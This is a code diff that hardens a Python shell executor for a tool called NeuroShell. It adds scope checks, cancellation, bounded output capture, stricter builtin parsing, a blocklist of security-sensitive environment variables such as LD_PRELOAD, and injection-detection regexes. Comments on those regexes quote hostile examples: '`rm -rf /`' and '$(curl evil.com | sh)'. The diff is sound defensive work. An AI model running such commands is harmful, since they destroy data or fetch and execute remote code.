@@ -1,5 +1,5 @@
 # Copyright (c) 2024-2026 Abneesh Singh. All rights reserved.
-# Proprietary and Confidential - see LICENSE.txt
+# SPDX-License-Identifier: Apache-2.0
 """
 NeuroShell Shell Executor — Production Grade
 Executes commands with real-time streaming, process lifecycle management,
@@ -12,6 +12,7 @@ import re
 import shutil
 import signal
 import subprocess
+import sys
 import threading
 import time
 import uuid
@@ -63,7 +64,7 @@ class ResourceUsage:
         return " | ".join(parts) if parts else "minimal"
 
     @staticmethod
-    def _human_size(nbytes: int) -> str:
+    def _human_size(nbytes: float) -> str:
         for unit in ("B", "KB", "MB", "GB"):
             if nbytes < 1024:
                 return f"{nbytes:.1f}{unit}"
@@ -158,6 +159,7 @@ class BackgroundJob:
             "command": self.command,
             "pid": self.pid,
             "running": self.is_running,
+            "is_running": self.is_running,
             "elapsed_s": self.elapsed_s,
             "exit_code": self.process.returncode,
         }
@@ -185,6 +187,7 @@ class ShellExecutor:
 
     MAX_OUTPUT_BUFFER = 10 * 1024 * 1024   # 10 MB max output capture
     MAX_SNAPSHOT_FILE = 10 * 1024 * 1024    # 10 MB max per-file snapshot
+    MAX_SNAPSHOT_TOTAL = 50 * 1024 * 1024   # 50 MB per snapshot, across all targets
     GRACEFUL_KILL_TIMEOUT = 3               # seconds before SIGKILL
 
     def __init__(self, config):
@@ -194,6 +197,7 @@ class ShellExecutor:
         self._env = os.environ.copy()
         self._custom_env: dict[str, str] = {}
         self._snapshots: list[StateSnapshot] = []
+        self._snapshot_lock = threading.RLock()
         self._max_snapshots = getattr(config, "undo_snapshots", 20)
         self._system = platform.system()
         self._dir_stack: list[str] = []
@@ -242,6 +246,8 @@ class ShellExecutor:
         snapshot_paths: list[str] | None = None,
         env_overrides: dict[str, str] | None = None,
         stdin_data: str | None = None,
+        cancellation_event: threading.Event | None = None,
+        allow_background: bool = True,
     ) -> ExecutionResult:
         """
         Execute a command with full lifecycle management.
@@ -256,13 +262,27 @@ class ShellExecutor:
             env_overrides:    Extra environment variables for this command
             stdin_data:       Data to pipe to stdin
         """
-        shell = shell or getattr(self.config, "default_shell", self._detect_default_shell())
+        shell = str(shell or getattr(self.config, "default_shell", None) or self._detect_default_shell())
         start_time = time.time()
         self._cancelled = False
         self._total_commands += 1
+        if not isinstance(command, str) or not command.strip() or "\x00" in command:
+            return self._make_error_result("", 1, "Empty or invalid command", start_time, shell)
+        if cancellation_event is not None and cancellation_event.is_set():
+            return self._make_cancelled_result(command, start_time, shell)
+
+        # Scope applies to persistent builtins and background jobs as well as
+        # child processes. Denied commands must not change cwd/environment.
+        from core.scope_client import require_scope
+        try:
+            require_scope('command', command)
+        except PermissionError as exc:
+            return self._make_error_result(command, 126, str(exc), start_time, shell)
 
         # ─── Background job detection ───
         if command.rstrip().endswith("&") and not command.rstrip().endswith("&&"):
+            if not allow_background:
+                return self._make_error_result(command, 1, "Background jobs are unavailable in this session", start_time, shell)
             return self._launch_background(command.rstrip()[:-1].strip(), shell)
 
         # ─── Directory change handling ───
@@ -270,35 +290,66 @@ class ShellExecutor:
         if builtin_result is not None:
             return builtin_result
 
-        # ─── Smart command pre-processing (auto-wrapping) ───
-        command = self._preprocess_command(command, shell)
+        # ─── Secondary injection guard BEFORE preprocessing (so Base64/temp-file wrappers cannot mask payloads) ───
+        raw_injection_error = self._check_injection(command, allow_multiline=True, shell=shell)
+        if raw_injection_error:
+            return self._make_error_result(command, 1, raw_injection_error, start_time, shell)
 
-        # ─── Secondary injection guard (defense-in-depth) ───
-        injection_error = self._check_injection(command)
-        if injection_error:
-            return self._make_error_result(command, 1, injection_error, start_time, shell)
+        # ─── Smart command pre-processing (auto-wrapping) ───
+        try:
+            rendered_command = self._preprocess_command(command, shell)
+        except (OSError, ValueError) as exc:
+            self._cleanup_pending_temp_files()
+            return self._make_error_result(command, 1, str(exc), start_time, shell)
+        if rendered_command != command:
+            try:
+                require_scope('command', rendered_command)
+            except PermissionError as exc:
+                self._cleanup_pending_temp_files()
+                return self._make_error_result(command, 126, str(exc), start_time, shell)
+            injection_error = self._check_injection(rendered_command, allow_multiline=True, shell=shell)
+            if injection_error:
+                self._cleanup_pending_temp_files()
+                return self._make_error_result(rendered_command, 1, injection_error, start_time, shell)
+        command = rendered_command
 
         # ─── Pre-execution snapshot ───
         if capture_snapshot and snapshot_paths:
             self._take_snapshot(command, snapshot_paths)
 
         # ─── Build shell command ───
-        shell_cmd, shell_executable = self._build_shell_command(command, shell)
+        try:
+            shell_cmd, shell_executable = self._build_shell_command(command, shell)
+        except (OSError, ValueError) as exc:
+            self._cleanup_pending_temp_files()
+            return self._make_error_result(command, 127, str(exc), start_time, shell)
 
         # ─── Build environment ───
         exec_env = self._build_env(env_overrides)
 
         # ─── Execute ───
         try:
+            if cancellation_event is not None and cancellation_event.is_set():
+                return self._make_cancelled_result(command, start_time, shell)
+            child_stdin: int | None
+            if stdin_data is not None:
+                child_stdin = subprocess.PIPE
+            else:
+                try:
+                    child_stdin = None if (sys.stdin is not None and sys.stdin.isatty()) else subprocess.DEVNULL
+                except Exception:
+                    child_stdin = subprocess.DEVNULL
             process = subprocess.Popen(
                 shell_cmd,
                 stdout=subprocess.PIPE,
                 stderr=subprocess.PIPE,
-                stdin=subprocess.PIPE if stdin_data else None,
+                stdin=child_stdin,
                 cwd=self._cwd,
                 env=exec_env,
                 shell=False,
                 text=True,
+                encoding="utf-8",
+                errors="replace",
                 bufsize=1,
                 creationflags=(subprocess.CREATE_NEW_PROCESS_GROUP | subprocess.CREATE_NO_WINDOW) if self._system == "Windows" else 0,
                 start_new_session=(self._system != "Windows"),
@@ -317,7 +368,7 @@ class ShellExecutor:
             # Execute with streaming or batch
             result = self._execute_with_streaming(
                 process, command, shell, start_time, timeout,
-                stream_callback, stdin_data, resources,
+                stream_callback, stdin_data, resources, cancellation_event,
             )
             self._active_process = None
             self._total_duration_ms += result.duration_ms
@@ -351,82 +402,101 @@ class ShellExecutor:
         stream_callback: Callable | None,
         stdin_data: str | None,
         resources: ResourceUsage,
+        cancellation_event: threading.Event | None = None,
     ) -> ExecutionResult:
-        """Handle streaming output and process completion."""
-        stdout_lines = []
-        stderr_lines = []
-        total_bytes = 0
+        """Drain both pipes concurrently with one deadline and bounded buffers."""
+        import queue
+        events: queue.Queue[tuple[str, str | None]] = queue.Queue(maxsize=128)
+        stopping = threading.Event()
+        captured: dict[str, list[str]] = {"stdout": [], "stderr": []}
+        used = 0
+        truncated = False
 
-        # Send stdin data if provided
-        if stdin_data and process.stdin:
+        def emit(name: str, value: str | None) -> None:
+            while not stopping.is_set():
+                try:
+                    events.put((name, value), timeout=.05)
+                    return
+                except queue.Full:
+                    continue
+
+        def reader(name: str, pipe) -> None:
             try:
-                process.stdin.write(stdin_data)
-                process.stdin.close()
-            except (BrokenPipeError, OSError):
+                if pipe is not None:
+                    while not stopping.is_set():
+                        chunk = pipe.readline(4096)
+                        if not chunk:
+                            break
+                        emit(name, chunk)
+            except (OSError, ValueError):
+                pass
+            finally:
+                emit(name, None)
+
+        workers = [threading.Thread(target=reader, args=(name, getattr(process, name)), daemon=True)
+                   for name in ("stdout", "stderr")]
+        for worker in workers:
+            worker.start()
+
+        def write_input() -> None:
+            try:
+                if process.stdin:
+                    process.stdin.write(stdin_data or "")
+                    process.stdin.close()
+            except (BrokenPipeError, OSError, ValueError):
                 pass
 
-        # Real-time streaming mode
-        if stream_callback and process.stdout:
-            stderr_chunks = []
-            def _drain_stderr():
-                if process.stderr:
-                    try:
-                        for err_line in process.stderr:
-                            stderr_chunks.append(err_line)
-                    except Exception:
-                        pass
-
-            err_thread = threading.Thread(target=_drain_stderr, daemon=True)
-            err_thread.start()
-
-            try:
-                for line in process.stdout:
-                    if self._cancelled:
-                        self._terminate_process(process)
-                        err_thread.join(timeout=0.5)
-                        return self._make_cancelled_result(command, start_time, shell)
-
-                    total_bytes += len(line)
-                    if total_bytes <= self.MAX_OUTPUT_BUFFER:
-                        stdout_lines.append(line)
-                    stream_callback(line.rstrip("\n"))
-
-                effective_timeout = timeout if timeout > 0 else None
-                process.wait(timeout=effective_timeout)
-                err_thread.join(timeout=1.0)
-                stderr_lines = stderr_chunks
-
-            except subprocess.TimeoutExpired:
+        if process.stdin:
+            threading.Thread(target=write_input, daemon=True).start()
+        deadline = time.monotonic() + max(0.0, timeout - (time.time() - start_time)) if timeout > 0 else None
+        finished = 0
+        failure = None
+        try:
+            while finished < 2 or process.poll() is None:
+                if self._cancelled or (cancellation_event is not None and cancellation_event.is_set()):
+                    self._terminate_process(process)
+                    failure = self._make_cancelled_result(command, start_time, shell)
+                    break
+                if deadline is not None and time.monotonic() >= deadline:
+                    self._terminate_process(process)
+                    failure = self._make_timeout_result(command, timeout, start_time, shell)
+                    break
+                try:
+                    name, chunk = events.get(timeout=.025)
+                except queue.Empty:
+                    continue
+                if chunk is None:
+                    finished += 1
+                    continue
+                encoded = chunk.encode("utf-8", "replace")
+                remaining = max(0, self.MAX_OUTPUT_BUFFER - used)
+                accepted = encoded[:remaining].decode("utf-8", "ignore")
+                if accepted:
+                    captured[name].append(accepted)
+                    if stream_callback:
+                        stream_callback(accepted.rstrip("\n"))
+                used += min(len(encoded), remaining)
+                truncated = truncated or len(encoded) > remaining
+            if failure is not None:
+                failure.stdout = "".join(captured["stdout"])
+                failure.stderr = "".join(captured["stderr"]) + (failure.stderr or "")
+                return failure
+            if truncated:
+                captured["stderr"].append("\n[output truncated at configured buffer limit]\n")
+            return ExecutionResult(
+                command=command, exit_code=process.returncode or 0,
+                stdout="".join(captured["stdout"]), stderr="".join(captured["stderr"]),
+                duration_ms=round((time.time() - start_time) * 1000, 1),
+                shell=shell, cwd=self._cwd,
+                status=ExecutionStatus.SUCCESS if process.returncode == 0 else ExecutionStatus.FAILED,
+                pid=process.pid, resources=resources,
+            )
+        finally:
+            stopping.set()
+            if process.poll() is None:
                 self._terminate_process(process)
-                err_thread.join(timeout=0.5)
-                return self._make_timeout_result(command, timeout, start_time, shell)
-
-        else:
-            # Batch mode
-            try:
-                effective_timeout = timeout if timeout > 0 else None
-                stdout, stderr = process.communicate(timeout=effective_timeout)
-                stdout_lines = [stdout]
-                stderr_lines = [stderr]
-            except subprocess.TimeoutExpired:
-                self._terminate_process(process)
-                return self._make_timeout_result(command, timeout, start_time, shell)
-
-        duration = (time.time() - start_time) * 1000
-        status = ExecutionStatus.SUCCESS if process.returncode == 0 else ExecutionStatus.FAILED
-
-        return ExecutionResult(
-            command=command,
-            exit_code=process.returncode or 0,
-            stdout="".join(stdout_lines),
-            stderr="".join(stderr_lines),
-            duration_ms=round(duration, 1),
-            shell=shell,
-            cwd=self._cwd,
-            status=status,
-            pid=process.pid,
-            resources=resources,
-        )
+            for worker in workers:
+                worker.join(timeout=.5)
 
     # ── Process Lifecycle ──────────────────────────────────
 
@@ -439,6 +509,9 @@ class ShellExecutor:
     def _terminate_process(self, process: subprocess.Popen):
         """Gracefully terminate a process with escalation to SIGKILL."""
         try:
+            killpg = getattr(os, "killpg", None)
+            getpgid = getattr(os, "getpgid", None)
+            sigkill = getattr(signal, "SIGKILL", None)
             if psutil and process.pid:
                 try:
                     parent = psutil.Process(process.pid)
@@ -455,6 +528,15 @@ class ShellExecutor:
                             p.kill()
                         except (psutil.NoSuchProcess, psutil.AccessDenied):
                             pass
+                    if self._system != "Windows" and killpg is not None and getpgid is not None and sigkill is not None:
+                        try:
+                            killpg(getpgid(process.pid), sigkill)
+                        except (ProcessLookupError, OSError):
+                            pass
+                    try:
+                        process.wait(timeout=2)
+                    except (subprocess.TimeoutExpired, OSError):
+                        pass
                     return
                 except (psutil.NoSuchProcess, psutil.AccessDenied):
                     pass
@@ -469,20 +551,26 @@ class ShellExecutor:
                 except Exception:
                     process.terminate()
             else:
-                try:
-                    pgid = os.getpgid(process.pid)
-                    os.killpg(pgid, signal.SIGTERM)
-                except (ProcessLookupError, OSError):
+                if killpg is not None and getpgid is not None:
+                    try:
+                        pgid = getpgid(process.pid)
+                        killpg(pgid, signal.SIGTERM)
+                    except (ProcessLookupError, OSError):
+                        process.send_signal(signal.SIGTERM)
+                else:
                     process.send_signal(signal.SIGTERM)
 
             try:
                 process.wait(timeout=self.GRACEFUL_KILL_TIMEOUT)
             except subprocess.TimeoutExpired:
                 if self._system != "Windows":
-                    try:
-                        pgid = os.getpgid(process.pid)
-                        os.killpg(pgid, signal.SIGKILL)
-                    except (ProcessLookupError, OSError):
+                    if killpg is not None and getpgid is not None and sigkill is not None:
+                        try:
+                            pgid = getpgid(process.pid)
+                            killpg(pgid, sigkill)
+                        except (ProcessLookupError, OSError):
+                            process.kill()
+                    else:
                         process.kill()
                 else:
                     try:
@@ -501,6 +589,8 @@ class ShellExecutor:
 
     def _monitor_resources(self, pid: int, resources: ResourceUsage):
         """Monitor resource usage of a process in a background thread."""
+        if psutil is None:
+            return
         try:
             proc = psutil.Process(pid)
             while proc.is_running() and proc.status() != psutil.STATUS_ZOMBIE:
@@ -528,45 +618,58 @@ class ShellExecutor:
 
     def _launch_background(self, command: str, shell: str) -> ExecutionResult:
         """Launch a command in the background."""
+        start_time = time.time()
+        from core.scope_client import require_scope
+        try:
+            require_scope('command', command)
+            injection_error = self._check_injection(command, allow_multiline=True, shell=shell)
+            if injection_error:
+                return self._make_error_result(command, 1, injection_error, start_time, shell)
+        except PermissionError as exc:
+            return self._make_error_result(command, 126, str(exc), start_time, shell)
         # Reap any finished jobs so file descriptors are not retained
         # by long-running daemons that never call list_jobs().
         self._cleanup_finished_jobs()
 
         max_jobs = getattr(getattr(self.config, "executor", None), "max_background_jobs", 10)
-        active_jobs = sum(1 for j in self._bg_jobs.values() if j.process.poll() is None)
+        with self._jobs_lock:
+            active_jobs = sum(1 for j in self._bg_jobs.values() if j.process.poll() is None)
         if active_jobs >= max_jobs:
             return ExecutionResult(
                 command=command,
                 exit_code=1,
+                stdout="", shell=shell, cwd=self._cwd,
                 stderr=f"Background job limit reached ({active_jobs}/{max_jobs}). Stop existing jobs first.",
                 duration_ms=0,
             )
 
-        shell_cmd, shell_executable = self._build_shell_command(command, shell)
-        start_time = time.time()
-
         try:
+            prepared_command = self._preprocess_command(command, shell)
+            shell_cmd, shell_executable = self._build_shell_command(prepared_command, shell)
             process = subprocess.Popen(
                 shell_cmd,
+                stdin=subprocess.DEVNULL,
                 stdout=subprocess.PIPE,
                 stderr=subprocess.PIPE,
                 cwd=self._cwd,
                 env=self._build_env(),
                 shell=False,
                 text=True,
+                encoding="utf-8",
+                errors="replace",
                 creationflags=(subprocess.CREATE_NEW_PROCESS_GROUP | subprocess.CREATE_NO_WINDOW) if self._system == "Windows" else 0,
                 start_new_session=(self._system != "Windows"),
             )
 
-            self._job_counter += 1
-            job_id = f"bg_{self._job_counter}"
-            job = BackgroundJob(
-                job_id=job_id,
-                command=command,
-                process=process,
-                start_time=start_time,
-            )
             with self._jobs_lock:
+                self._job_counter += 1
+                job_id = f"bg_{self._job_counter}"
+                job = BackgroundJob(
+                    job_id=job_id,
+                    command=command,
+                    process=process,
+                    start_time=start_time,
+                )
                 self._bg_jobs[job_id] = job
 
             # Collect output with bounded 10,000-line rolling buffer to prevent memory leaks
@@ -584,6 +687,21 @@ class ShellExecutor:
             threading.Thread(target=_drain, args=(job.process.stdout, job.output_lines), daemon=True).start()
             threading.Thread(target=_drain, args=(job.process.stderr, job.error_lines), daemon=True).start()
 
+            # A background CMD process may not have opened its temporary script
+            # yet. Transfer ownership until process exit instead of deleting it
+            # as soon as Popen returns.
+            temp_files = self._pending_temp_files[:]
+            self._pending_temp_files.clear()
+            if temp_files:
+                def cleanup_scripts():
+                    process.wait()
+                    for path in temp_files:
+                        try:
+                            Path(path).unlink(missing_ok=True)
+                        except OSError:
+                            pass
+                threading.Thread(target=cleanup_scripts, daemon=True, name='background-script-cleanup').start()
+
             return ExecutionResult(
                 command=command,
                 exit_code=0,
@@ -597,6 +715,9 @@ class ShellExecutor:
             )
         except Exception as e:
             return self._make_error_result(command, 1, str(e), start_time, shell)
+
+        finally:
+            self._cleanup_pending_temp_files()
 
     def list_jobs(self) -> list[dict]:
         """List all background jobs."""
@@ -650,36 +771,81 @@ class ShellExecutor:
         """Handle shell builtins: cd, pushd, popd, export/set."""
         cmd_stripped = command.strip()
         cmd_lower = cmd_stripped.lower()
+        from core.shell_syntax import has_shell_operators, shell_name
+        dialect = shell_name(shell)
+        if has_shell_operators(cmd_stripped):
+            return None
+
+        def directory_target(source: str) -> str | None:
+            """Parse literal directory arguments in the selected shell's syntax."""
+            import shlex
+
+            source = source.strip()
+            if dialect in {"powershell", "pwsh"}:
+                source = re.sub(r"^-(?:LiteralPath|Path)\s+", "", source, flags=re.I)
+                if re.fullmatch(r"'(?:[^']|'')*'", source):
+                    return source[1:-1].replace("''", "'")
+                if re.fullmatch(r'"[^"$`]*"', source):
+                    return source[1:-1]
+                if re.fullmatch(r"[^\s'\"$`]+", source) and not source.startswith("-"):
+                    return source
+            elif dialect == "cmd":
+                source = re.sub(r"^/d\s+", "", source, flags=re.I)
+                if not any(char in source for char in '%!'):
+                    return source[1:-1] if source.startswith('"') and source.endswith('"') else source
+            else:
+                if source.startswith("-- "):
+                    source = source[3:].lstrip()
+                # Expressions belong to the shell; single-quoted arguments are literal.
+                if not (source.startswith("'") and source.endswith("'")) and any(char in source for char in '$`'):
+                    return None
+                try:
+                    values = shlex.split(source)
+                except ValueError:
+                    return None
+                if len(values) == 1:
+                    return values[0]
+            return None
 
         # ─── cd / Set-Location ───
         target = None
-        if cmd_lower.startswith("cd "):
-            target = cmd_stripped[3:].strip().strip('"').strip("'")
-        elif cmd_lower.startswith("set-location "):
-            target = cmd_stripped[13:].strip().strip('"').strip("'")
+        if cmd_lower == "cd -":
+            target = self._prev_cwd
+        elif cmd_lower.startswith("cd "):
+            target = directory_target(cmd_stripped[3:])
+        elif dialect in {"powershell", "pwsh"} and cmd_lower.startswith("set-location "):
+            target = directory_target(cmd_stripped[13:])
         elif cmd_lower == "cd":
             target = str(Path.home())
-        elif cmd_lower == "cd -":
-            target = self._prev_cwd
 
         if target is not None:
             return self._handle_cd(command, target, start_time, shell)
 
         # ─── pushd ───
-        if cmd_lower.startswith("pushd"):
-            target = cmd_stripped[5:].strip().strip('"').strip("'") if len(cmd_stripped) > 5 else self._cwd
-            self._dir_stack.append(self._cwd)
-            return self._handle_cd(command, target, start_time, shell)
+        if cmd_lower == "pushd" or cmd_lower.startswith("pushd "):
+            target = directory_target(cmd_stripped[5:]) if len(cmd_stripped) > 5 else self._cwd
+            if target is None:
+                return None
+            previous = self._cwd
+            result = self._handle_cd(command, target, start_time, shell)
+            if result.exit_code == 0:
+                self._dir_stack.append(previous)
+            return result
 
         # ─── popd ───
         if cmd_lower == "popd":
             if self._dir_stack:
-                target = self._dir_stack.pop()
-                return self._handle_cd(command, target, start_time, shell)
+                target = self._dir_stack[-1]
+                result = self._handle_cd(command, target, start_time, shell)
+                if result.exit_code == 0:
+                    self._dir_stack.pop()
+                return result
             return self._make_error_result(command, 1, "Directory stack is empty", start_time, shell)
 
         # ─── export / set env ───
-        if cmd_lower.startswith("export ") or (self._system == "Windows" and cmd_lower.startswith("set ")):
+        if ((dialect in {"bash", "sh", "zsh", "dash", "ksh"} and cmd_lower.startswith("export "))
+                or (dialect == "cmd" and cmd_lower.startswith("set "))
+                or (dialect in {"powershell", "pwsh"} and cmd_lower.startswith("$env:"))):
             return self._handle_env_set(command, start_time, shell)
 
         return None
@@ -687,9 +853,9 @@ class ShellExecutor:
     def _handle_cd(self, command: str, target: str, start_time: float, shell: str) -> ExecutionResult:
         """Handle directory change with ~ expansion and validation."""
         try:
-            # Expand ~ and environment variables
+            # Shell expressions are left to the interpreter by the caller.
+            # Expanding process-global environment here would change literals.
             target = os.path.expanduser(target)
-            target = os.path.expandvars(target)
 
             new_path = (Path(self._cwd) / target).resolve()
 
@@ -719,23 +885,56 @@ class ShellExecutor:
         except Exception as e:
             return self._make_error_result(command, 1, str(e), start_time, shell)
 
+    _PROTECTED_ENV_VARS = frozenset({
+        "LD_PRELOAD", "LD_AUDIT", "LD_LIBRARY_PATH",
+        "DYLD_INSERT_LIBRARIES", "DYLD_LIBRARY_PATH",
+        "BASH_ENV", "ENV", "PYTHONSTARTUP",
+        "COMSPEC", "PATHEXT", "GIT_SSH_COMMAND",
+        "NEUROSHELL_SAFETY", "NEUROSHELL_POLICY_PROFILE", "NEUROSHELL_USER_ROLE",
+    })
+
     def _handle_env_set(self, command: str, start_time: float, shell: str) -> ExecutionResult:
         """Handle export VAR=value or set VAR=value."""
         try:
-            if command.strip().lower().startswith("export "):
-                assignment = command.strip()[7:]
-            else:
-                assignment = command.strip()[4:]
+            import shlex
 
+            from core.shell_syntax import shell_name
+            dialect = shell_name(shell)
+            source = command.strip()
+            assignment = source[5:] if dialect in {"powershell", "pwsh"} else source[4:] if dialect == "cmd" else source[7:]
+            if dialect == "cmd" and assignment.startswith('"') and assignment.endswith('"'):
+                assignment = assignment[1:-1]
             if "=" in assignment:
-                key, value = assignment.split("=", 1)
+                key, raw = assignment.split("=", 1)
                 key = key.strip()
-                value = value.strip().strip('"').strip("'")
+                if not re.fullmatch(r"[A-Za-z_][A-Za-z0-9_]*", key):
+                    raise ValueError("Invalid environment variable name")
+                if key.upper() in self._PROTECTED_ENV_VARS:
+                    raise PermissionError(f"Persistent modification of security-sensitive environment variable '{key}' is blocked")
+                if dialect == "cmd":
+                    if any(char in raw for char in '%!'):
+                        raise ValueError("Use a literal value for persistent environment assignments")
+                    value = raw
+                elif dialect in {"powershell", "pwsh"}:
+                    raw = raw.strip()
+                    if raw.startswith("'") and raw.endswith("'"):
+                        value = raw[1:-1].replace("''", "'")
+                    elif re.fullmatch(r'"[^"$`]*"|[A-Za-z0-9_./\\:-]*', raw):
+                        value = raw[1:-1] if raw.startswith('"') else raw
+                    else:
+                        raise ValueError("Use a literal value for persistent environment assignments")
+                else:
+                    if not (raw.startswith("'") and raw.endswith("'")) and any(char in raw for char in '$`'):
+                        raise ValueError("Use a literal value for persistent environment assignments")
+                    values = shlex.split(raw)
+                    if len(values) > 1:
+                        raise ValueError("Quote an environment value containing spaces")
+                    value = values[0] if values else ''
                 self._env[key] = value
                 self._custom_env[key] = value
                 return ExecutionResult(
                     command=command, exit_code=0,
-                    stdout=f"{key}={value}", stderr="",
+                    stdout="", stderr="",
                     duration_ms=round((time.time() - start_time) * 1000, 1),
                     shell=shell, cwd=self._cwd, status=ExecutionStatus.SUCCESS,
                 )
@@ -809,15 +1008,15 @@ class ShellExecutor:
     _INJECTION_PATTERNS = [
         # Null byte injection (common in HTTP-sourced payloads)
         (re.compile(r"\x00"), "null byte detected in command"),
-        # Newline smuggling — injects a second command on a new line
-        (re.compile(r"\r|(?<!\\)\n"), "newline injection detected"),
-        # Backtick subshell execution: `rm -rf /`
-        (re.compile(r"`[^`]{1,200}`"), "backtick subshell injection detected"),
-        # $(...) subshell: $(curl evil.com | sh)
-        (re.compile(r"\$\([^)]{1,200}\)"), "$(...) subshell injection detected"),
+        # Newline / bare carriage-return smuggling
+        (re.compile(r"\r(?!\n)|(?<!\\)\n"), "newline injection detected"),
+        # Backtick subshell execution: `rm -rf /` (no arbitrary length cap)
+        (re.compile(r"`[^`]+`"), "backtick subshell injection detected"),
+        # $(...) subshell: $(curl evil.com | sh) (no arbitrary length cap)
+        (re.compile(r"\$\([^)]+\)"), "$(...) subshell injection detected"),
     ]
 
-    def _check_injection(self, command: str) -> str | None:
+    def _check_injection(self, command: str, *, allow_multiline: bool = False, shell: str | None = None) -> str | None:
         """Secondary injection guard — defense-in-depth last-line check.
 
         Scans for patterns that strongly indicate shell injection, not legitimate
@@ -837,12 +1036,21 @@ class ShellExecutor:
 
         allow_subst = getattr(self.config, "allow_command_substitution", False) is True
         _exec_log = __import__('logging').getLogger('neuroshell.executor')
+        from core.shell_syntax import mask_single_quoted_literals, shell_name
+        substitution_text = mask_single_quoted_literals(command, shell_name(shell or getattr(self.config, 'default_shell', 'bash')))
 
         for pattern, description in self._INJECTION_PATTERNS:
+            if allow_multiline and description == "newline injection detected":
+                # Even in multiline scripts, bare carriage return smuggling (\r not followed by \n) is never legitimate.
+                if re.search(r"\r(?!\n)", command):
+                    _exec_log.warning("Injection guard triggered: bare CR | cmd=%r", command[:80])
+                    return "Security: bare carriage return injection detected — command blocked"
+                continue  # Explicit scripts retain their line boundaries.
             # When command substitution is explicitly allowed, skip subshell patterns
             if allow_subst and ("subshell" in description):
                 continue
-            if pattern.search(command):
+            scanned = substitution_text if 'subshell' in description else command
+            if pattern.search(scanned):
                 _exec_log.warning("Injection guard triggered: %s | cmd=%r", description, command[:80])
                 return f"Security: {description} — command blocked"
         return None
@@ -857,6 +1065,8 @@ class ShellExecutor:
         """
         if self._system != "Windows":
             return command
+        from core.shell_syntax import shell_name
+        dialect = shell_name(shell)
 
         stripped = command.strip()
         if not stripped:
@@ -864,7 +1074,7 @@ class ShellExecutor:
 
         # ── Multi-line script handling ──
         if "\n" in stripped:
-            return self._handle_multiline(stripped, shell)
+            return self._handle_multiline(stripped, shell) if dialect == "cmd" else command
 
         # Already wrapped — don't double-wrap
         lower = stripped.lower()
@@ -876,7 +1086,11 @@ class ShellExecutor:
         # ── CMD built-in wrapping ──
         if first_token in self._CMD_BUILTINS:
             # If running in PowerShell, wrap with cmd /c
-            if shell in ("powershell", "pwsh"):
+            if dialect in ("powershell", "pwsh"):
+                if first_token in {"rd", "rmdir", "del"} and re.search(r"\s/[sq](?:\s|$)", lower):
+                    return f"cmd /d /c {stripped}"
+                if first_token in {"echo", "type", "copy", "del", "ren", "rename", "move", "sort", "where", "rmdir", "set", "cls"}:
+                    return command
                 return f"cmd /c {stripped}"
             return command
 
@@ -887,9 +1101,8 @@ class ShellExecutor:
         )
         if is_ps_cmdlet:
             # If running in CMD, wrap with powershell -Command
-            if shell == "cmd":
-                escaped = stripped.replace('"', '\\"')
-                return f'powershell -NoProfile -Command "{escaped}"'
+            if dialect == "cmd":
+                return self._wrap_powershell(stripped)
             return command
 
         # ── Pipe to PS cmdlets (e.g., "netstat | Select-String 80") ──
@@ -901,9 +1114,8 @@ class ShellExecutor:
                     pipe_cmd in self._PS_STANDALONE
                     or any(pipe_cmd.startswith(p) for p in self._PS_VERB_PREFIXES)
                 )
-                if is_pipe_ps and shell == "cmd":
-                    escaped = stripped.replace('"', '\\"')
-                    return f'powershell -NoProfile -Command "{escaped}"'
+                if is_pipe_ps and dialect == "cmd":
+                    return self._wrap_powershell(stripped)
 
         # ── Interactive program detection ──
         if first_token in self._INTERACTIVE_PROGRAMS:
@@ -917,6 +1129,18 @@ class ShellExecutor:
                     return command  # nslookup with no args is fine with timeout
 
         return command
+
+    @staticmethod
+    def _wrap_powershell(script: str) -> str:
+        """Transport exact script text without another shell's quote rules.
+
+        Backslash-escaping quotes is not CMD/PowerShell quoting. UTF-16LE
+        EncodedCommand keeps embedded quotes/metacharacters literal at the
+        transport layer; the original script is still assessed before wrapping.
+        """
+        import base64
+        payload = base64.b64encode(script.encode("utf-16-le")).decode("ascii")
+        return f"powershell -NoProfile -EncodedCommand {payload}"
 
     def _handle_multiline(self, script: str, shell: str) -> str:
         """Save multi-line script to temp file and execute it.
@@ -941,7 +1165,7 @@ class ShellExecutor:
             return f'{ps_exe} -NoProfile -ExecutionPolicy Bypass -File "{temp_path}"'
         else:
             with tempfile.NamedTemporaryFile(
-                mode="w", suffix=".bat", delete=False, dir=temp_dir
+                mode="w", suffix=".bat", delete=False, dir=temp_dir, encoding="utf-8"
             ) as f:
                 f.write("@echo off\n" + script)
                 temp_path = f.name
@@ -963,6 +1187,11 @@ class ShellExecutor:
 
     def _build_shell_command(self, command: str, shell: str) -> tuple:
         """Build platform-specific shell command."""
+        from core.shell_syntax import shell_name
+        dialect = shell_name(shell)
+        executable = shutil.which(shell)
+        if executable is None:
+            raise FileNotFoundError(f"Requested shell is not installed: {shell}")
         if self._system == "Windows":
             lower = command.strip().lower()
             # If the command already explicitly invokes a shell or WSL, execute it as a raw string
@@ -970,23 +1199,19 @@ class ShellExecutor:
             if lower.startswith("powershell ") or lower.startswith("pwsh ") or lower.startswith("cmd ") or lower.startswith("wsl ") or lower.startswith("wsl.exe "):
                 return (command, None)
 
-            if shell == "powershell" or shell == "pwsh":
-                ps_exe = shutil.which("pwsh") or shutil.which("powershell") or "powershell"
-                return ([ps_exe, "-NoProfile", "-NonInteractive", "-Command", command], None)
-            elif shell == "cmd":
-                return (["cmd", "/c", command], None)
-            elif shell == "bash":
-                bash_exe = shutil.which("bash")
-                if bash_exe:
-                    return ([bash_exe, "-c", command], None)
-                return (["cmd", "/c", command], None)
-        else:
-            shell_path = shutil.which(shell) or f"/usr/bin/{shell}"
-            if os.path.exists(shell_path):
-                return ([shell_path, "-c", command], None)
-            return (["/bin/sh", "-c", command], None)
-
-        return ([command], None)
+        if dialect in {"powershell", "pwsh"}:
+            script = "[Console]::OutputEncoding = [System.Text.UTF8Encoding]::new($false); $OutputEncoding = [Console]::OutputEncoding; " + command
+            # Pass a single literal argv element through Popen(shell=False).
+            # EncodedCommand makes PowerShell serialize redirected errors as
+            # CLIXML; Command preserves text streams and native script status.
+            return ([executable, "-NoProfile", "-NonInteractive", "-Command", script], None)
+        if dialect == "cmd":
+            # CMD does not use the C runtime's backslash-escaped quote rules.
+            # Popen(list) would turn embedded quotes into \" and change paths.
+            return (subprocess.list2cmdline([executable]) + ' /d /s /c "chcp 65001>nul & ' + command + '"', None)
+        if dialect in {"bash", "sh", "zsh", "fish", "dash", "ksh"}:
+            return ([executable, "-c", command], None)
+        raise ValueError(f"Unsupported shell: {shell}")
 
